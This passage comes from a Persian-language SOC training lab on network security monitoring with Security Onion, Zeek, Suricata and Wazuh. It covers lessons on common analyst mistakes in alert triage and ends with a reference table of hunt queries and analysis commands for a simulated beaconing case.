+چرا : suppress روی IP همه‌ی رفتارهای آن rule را روی آن IP پاک می‌کند. روی DC یعنی کور شدن دقیقاً جایی که مهاجم می‌خواهد برسد.
+درس : روی الگو tune کن، نه روی مهم‌ترین IP شبکه.
+
+### 6.4 ‏query خالی که دروغ می‌گوید
+
+موقعیت : ‏analyst در SO 2.4 می‌زند `http.host:"dl.kb-update-check.test"`. نتیجه : صفر.
+‏junior : می‌نویسد «هیچ host دیگری با این دامنه HTTP نداشته».
+‏senior : قبل از هر نتیجه‌ی منفی، query را روی یک نمونه‌ی مثبت شناخته‌شده تست می‌کند. می‌بیند فیلد در SO اسمش `http.virtual_host` است.
+چرا : نام فیلدها در هر pipeline فرق می‌کند. query با فیلد ناموجود خطا نمی‌دهد، فقط چیزی پیدا نمی‌کند.
+درس : هر «چیزی پیدا نشد» یک کنترل مثبت لازم دارد.
+
+### 6.5 زمان alert، زمان آلودگی نیست
+
+موقعیت : ‏alert ساعت 10:02. ‏analyst ‏timeline را از 10:02 شروع می‌کند و در host از 10:00 به بعد را نگاه می‌کند.
+‏junior : چیزی قبل از 10:02 نمی‌بیند، چون نگاه نکرده.
+‏senior : در Sysmon، والد process عامل را دنبال می‌کند تا جایی که زنجیره به explorer یا یک سرویس برسد. ‏wscript در 09:57:40 را پیدا می‌کند.
+چرا : ‏loader‌ها عمداً قبل از اولین تماس صبر می‌کنند. ‏alert شبکه وقتی می‌آید که شبکه درگیر شود، نه وقتی کاربر کلیک کرد.
+درس : ‏timeline از ریشه‌ی process tree شروع می‌شود، نه از alert.
+
+### 6.6 ‏PCAP اول، تحلیل بعد
+
+موقعیت : یک alert مهم آخر شیفت. ‏analyst تصمیم می‌گیرد فردا PCAP را بگیرد.
+‏junior : فرض می‌کند PCAP «در SO هست».
+‏senior : قبل از هر چیز PCAP stream‌های مهم را دانلود و hash می‌کند و در case folder می‌گذارد. بعد تحلیل.
+چرا : ‏PCAP روی sensor تا پر شدن دیسک می‌ماند. در شبکه‌ای پرترافیک این می‌تواند ساعت‌ها باشد. Zeek می‌ماند، بایت‌ها نه. و بدون بایت، hash فایل و محتوای جواب را نداری.
+درس : ‏evidence ای که تاریخ انقضا دارد، اول جمع می‌شود.
+
+### 6.7 ‏DNS کمتر از HTTP
+
+موقعیت : هفت check-in ‏HTTP با نام دامنه، ولی فقط دو query ‏DNS.
+‏junior : «پنج تا مستقیم به IP رفته‌اند. ‏hardcoded IP هم دارد.»
+‏senior : به TTL ‏300 و فاصله‌ی دو query نگاه می‌کند. می‌بیند DNS ‏client ویندوز جواب را cache کرده. ‏`http.virtual_host` هم در هر هفت درخواست نام دارد، نه IP.
+چرا : ‏cache در client، و در شبکه‌ی واقعی cache در DC و forwarder، رابطه‌ی یک‌به‌یک DNS و اتصال را می‌شکند.
+درس : قبل از نتیجه گرفتن از شمارش DNS، به TTL و cache فکر کن.
+
+## 7. خلاصه‌ی دستورها و query‌ها
+
+| دستور یا query | ابزار | کاربرد | نمونه‌ی آماده |
+|---|---|---|---|
+| ‏`rule.uuid` | ‏SO Hunt | همه‌ی alert‌های یک SID | `rule.uuid:1130020 \| groupby source.ip destination.ip` |
+| ‏`network.community_id` | ‏SO Hunt | همه‌ی رکوردهای یک اتصال در Suricata و Zeek | `network.community_id:"1:Rk2p0Vq9bWm3yX8aT1cZ4uH7sLs=" \| groupby event.module event.dataset` |
+| ‏conn | ‏SO Hunt | اتصال‌های یک جفت و وضعیتشان | `event.dataset:conn AND source.ip:10.10.10.22 AND destination.ip:10.10.99.5 \| groupby destination.port connection.state` |
+| ‏http | ‏SO Hunt | ‏URI، status و UA | `event.dataset:http AND source.ip:10.10.10.22 \| groupby http.uri http.status_code http.useragent` |
+| ‏UA ‏hunt | ‏SO Hunt | همه‌ی host‌ها با یک UA | `http.useragent:"Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1)" \| groupby source.ip` |
+| ‏dns | ‏SO Hunt | چه کسی یک نام را پرسید | `event.dataset:dns AND dns.query.name:*kb-update-check.test \| groupby source.ip dns.resolved_ip` |
+| ‏file | ‏SO Hunt | ‏hash و MIME یک فایل | `event.dataset:file AND log.id.fuid:FkT3bq9WmZ0x2N7cD5` |
+| ‏ssl | ‏SO Hunt | ‏SNI، نسخه و certificate | `event.dataset:ssl AND destination.ip:10.10.10.60 \| groupby ssl.server_name ssl.version` |
+| ‏`docker logs so-suricata` | ‏so01، SSH | خطای بارگذاری rule | `sudo docker logs so-suricata 2>&1 \| grep -iE 'error\|1130020' \| tail -5` |
+| ‏`find eve*.json` | ‏so01، SSH | پیدا کردن eve.json روی sensor | `sudo find /nsm -name 'eve*.json' -mmin -10` |
+| ‏`ls /nsm/soc/jobs` | ‏so01، SSH | فایل PCAP job | `sudo ls -lt /nsm/soc/jobs/ \| head -5` |
+| ‏`suricata -T` | ‏SRV-LNX01 | تست syntax ‏rule | `suricata -T -S L1-05-suricata.rules -c /etc/suricata/suricata.yaml` |
+| ‏`suricata -r` | ‏SRV-LNX01 | اجرای rule روی PCAP | `suricata -r case.pcap -S L1-05-suricata.rules -l /tmp/l105 -k none --set vars.address-groups.HOME_NET="[10.10.10.0/24]"` |
+| ‏`jq` روی eve.json | ‏SRV-LNX01 | خلاصه‌ی alert‌ها | `jq -r 'select(.event_type=="alert") \| [.timestamp,.src_ip,.dest_ip,.alert.signature_id] \| @tsv' /tmp/l105/eve.json` |
+| ‏`zeek -r` | ‏SRV-LNX01 | ساخت Zeek log از PCAP | `cd ~/cases/C105/zeek && /opt/zeek/bin/zeek -C -r ../c105-ws02.pcap LogAscii::use_json=T` |
+| ‏`tshark follow` | ‏SRV-LNX01 | دیدن request و response | `tshark -n -r c105-ws02.pcap -q -z follow,tcp,ascii,1` |
+| ‏`tshark --export-objects` | ‏SRV-LNX01 | استخراج فایل‌های HTTP | `tshark -n -r c105-ws02.pcap -q --export-objects http,objects` |
+| ‏`L1-05-nsm-pivot.sh` | ‏SRV-LNX01 | همه‌ی pivot در یک اجرا | `bash ~/L1-05/L1-05-nsm-pivot.sh ~/cases/C105/c105-ws02.pcap 10.10.10.22 10.10.99.5 80 ~/cases/C105` |
+| ‏`L1-05-alert-noise-report.py` | ‏SRV-LNX01 | تحلیل نویز قبل از tuning | `python3 ~/L1-05/L1-05-alert-noise-report.py so-1130023.ndjson --critical 10.10.10.10` |
+| ‏Wazuh ‏host side | ‏Wazuh Threat Hunting | ‏rule‌های L1-05 روی یک host | `agent.name:WS02 AND rule.id:(101500 OR 101501 OR 101502 OR 101510 OR 101511 OR 101512)` |
+| ‏`Get-WinEvent` ‏Defender | ‏WS02، PowerShell | ‏1116 و 1117 محلی | `Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-Windows Defender/Operational'; Id=1116,1117; StartTime=(Get-Date '2026-12-09T08:25:00Z')}` |
+| ‏`L1-05-Set-LabDnsZone.ps1` | ‏DC01، PowerShell admin | ‏zone آزمایشی | `.\L1-05-Set-LabDnsZone.ps1 -Install` |
+| ‏`L1-05-Invoke-UaSimulation.ps1` | ‏WS02، PowerShell | شبیه‌سازی | `.\L1-05-Invoke-UaSimulation.ps1 -Start -InitialDelay 30 -Interval 60 -Count 6` |
+
+دو نکته درباره‌ی جدول :
+- در سلول‌ها، خط عمودی داخل query با backslash آمده تا جدول نشکند. در کنسول بدون backslash بزن : `| groupby`.
+- تأیید هر query : اول روی نمونه‌ی مثبتی که می‌دانی هست اجرا کن (بخش 6.4).
